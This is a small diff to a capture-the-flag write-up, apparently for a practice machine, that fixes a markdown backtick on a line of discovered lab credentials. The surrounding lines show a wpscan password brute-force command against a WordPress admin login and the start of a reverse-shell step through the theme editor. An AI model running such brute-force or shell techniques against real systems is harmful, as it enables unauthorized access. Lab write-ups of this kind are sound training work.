@@ -85,7 +85,7 @@ Password Brute-Force
 wpscan --url http://internal.thm/blog -U admin -P /usr/share/wordlists/rockyou.txt
 ```
 
-* **Discovered Credentials:** `admin : my2boys
+* **Discovered Credentials:** `admin : my2boys`
 
 ### Reverse Shell via Theme Editor
 1. Authenticated to `http://internal.thm`.
